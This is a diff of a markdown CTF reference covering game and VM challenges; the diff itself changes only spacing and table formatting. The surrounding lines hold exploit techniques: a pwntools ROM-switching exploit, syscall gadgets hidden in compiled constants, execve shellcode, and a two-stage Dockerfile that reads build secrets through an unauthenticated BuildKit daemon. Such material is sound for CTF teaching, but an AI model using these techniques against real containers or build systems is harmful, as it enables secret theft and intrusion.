@@ -5,6 +5,7 @@ This reference is a debrandized preservation copy of imported CTF-skill material
 # CTF Misc - Games, VMs & Constraint Solving (Part 3)
 
 ## Table of Contents
+
 - [memfd_create Packed Binaries](#memfd_create-packed-binaries)
 - [Multi-Phase Interactive Crypto Game]
 - [Emulator ROM-Switching State Preservation]
@@ -50,11 +51,13 @@ open("dumped", "wb").write(decrypted)
 **Pattern:** Server presents a multi-phase challenge combining cryptography, game theory, and commitment-reveal protocols.
 
 **Phase structure:**
+
 1. **Phase 1 (AES-ECB decryption):** Decrypt pile values with provided key. Determine winner from game state.
 2. **Phase 2 (AES-CBC with derived keys):** Keys derived via SHA-256 chain from Phase 1 results. Decrypt to get game parameters.
 3. **Phase 3 (Interactive gameplay):** Play optimal moves in a combinatorial game, bound by commitment-reveal protocol.
 
 **Commitment-reveal (HMAC binding):**
+
 ```python
 import hmac, hashlib
 
@@ -69,6 +72,7 @@ def compute_binding_token(session_nonce, answer):
 ```
 
 **GF(2^8) arithmetic for game drain calculations:**
+
 ```python
 # Galois Field GF(256) used in some game mechanics (Nim variants)
 # Nim-value XOR determines winning/losing positions
@@ -91,6 +95,7 @@ def gf256_mul(a, b, poly=0x11b):
 ```
 
 **Game tree memoization (C++ for performance):**
+
 ```python
 # Python too slow for large state spaces — use C++ with memoization
 # State compression: encode all pile sizes into single integer
@@ -111,6 +116,7 @@ def is_winning(state):
 ```
 
 **Key insights:**
+
 - Multi-phase challenges require solving each phase sequentially — each phase's output feeds the next
 - HMAC commitment-reveal prevents guessing; you must compute the correct answer
 - GF(256) Nim variants require Sprague-Grundy theory, not brute force
@@ -123,11 +129,13 @@ def is_winning(state):
 **Pattern:** In emulator debuggers, the `/load` command may replace only the ROM program while preserving CPU state (registers, RAM, program counter). By switching between ROMs at specific PC values, you can execute arbitrary instruction sequences using instructions from different programs.
 
 **Key insight:** When a new ROM is loaded via the emulator's debug interface, the CPU state (registers, RAM, PC) remains unchanged. Only the program memory (ROM) is replaced. This means:
+
 - If ROM A has loaded secret data into RAM at certain addresses
 - And ROM B has a `display` instruction at the same PC where ROM A's execution paused
 - Loading ROM B at that point causes the CPU to execute ROM B's instruction (display) using ROM A's data (the secret)
 
 **Exploit workflow:**
+
 ```text
 1. Load ROM_A (contains INIT that loads secret into RAM)
 2. Step through ROM_A until secret data is in RAM
@@ -138,6 +146,7 @@ def is_winning(state):
 ```
 
 **Practical example:**
+
 ```python
 from pwn import *
 
@@ -159,12 +168,14 @@ print(f"Flag: {flag}")
 ```
 
 **When to recognize:**
+
 - Emulator/debugger challenge with `/load`, `/step`, `/run`, `/dump` commands
 - Multiple ROM files provided
 - One ROM initializes protected memory, another has display/output capabilities
 - the prompt mentions "ROM switching", "hot swap", or "state preservation"
 
 **Key lessons:**
+
 - Emulator debug interfaces that don't reset CPU state on ROM load create a state-mixing vulnerability
 - Combine instructions from different programs by loading them at the right PC values
 - Protected memory (read-only in one ROM's context) becomes accessible via another ROM's display instructions
@@ -341,7 +352,7 @@ GCC allows emoji as identifiers. `(😃==😃)` is compile-time constant `1`. Bu
 At `-O0`, `var = var + CONSTANT` compiles to `05 XX XX XX XX` (add eax, imm32). Jump to offset+1 to execute the constant bytes as instructions:
 
 | Target bytes | Instruction | Constant (decimal) |
-|-|-|-|
+| - | - | - |
 | `0f 05 c3` | syscall; ret | 12780815 |
 | `58 c3` | pop rax; ret | 50008 |
 | `5f c3` | pop rdi; ret | 50015 |
@@ -406,6 +417,7 @@ shellcode = asm(shellcraft.execve("/bin/sh", ["/bin/sh", "-c", "cat /flag*"]))
 **Attack (two-stage Dockerfile):**
 
 Stage 1 — Submit a Dockerfile that installs `buildctl` and triggers a nested build:
+
 ```dockerfile
 FROM moby/buildkit:v0.17.1-rootless
 COPY Dockerfile.exploit /tmp/Dockerfile
@@ -419,6 +431,7 @@ EOF
 ```
 
 Stage 2 — The nested Dockerfile (`Dockerfile.exploit`) mounts and reads the secret:
+
 ```dockerfile
 FROM alpine
 RUN -mount=type=secret,id=flag cat /run/secrets/flag; false
@@ -429,6 +442,7 @@ RUN -mount=type=secret,id=flag cat /run/secrets/flag; false
 **Key insight:** BuildKit's gRPC API on localhost is unauthenticated by default. Any container running in the same network namespace can submit build requests. The `-mount=type=secret` mechanism is designed for build-time secrets but relies on the daemon being inaccessible — if the daemon is exposed, any build can request any secret.
 
 **Alternative approach:** If `buildctl` is unavailable, use the BuildKit gRPC API directly:
+
 ```python
 # buildctl du / buildctl debug workers  — enumerate available workers
 # buildctl build -progress=plain — trace build output
@@ -447,6 +461,7 @@ Escape recipes (privileged mount, docker.sock, cgroup `release_agent`, `core_pat
 ### Container Information Leakage (CTF-specific)
 
 Even without escape, containers leak host info useful for misc challenges:
+
 - `/proc/self/cgroup` — container ID
 - `/proc/mounts` (or `/proc/self/mountinfo`) — overlayfs `upperdir` reveals host path used by `core_pattern` / `release_agent` payloads
 - `/sys/kernel/slab/*/cgroup/` — sibling container IDs (cgroup debug info)
@@ -535,6 +550,7 @@ def edge_distance(strip_a, strip_b):
 -
 
 ## References
+
 - public source 2026 "The Architect's Gambit": Multi-phase AES + HMAC + GF(256) Nim
 - "wromwarp": Emulator ROM-switching state preservation
 - iCTF 2013: Python marshal code injection, Benford's Law bypass
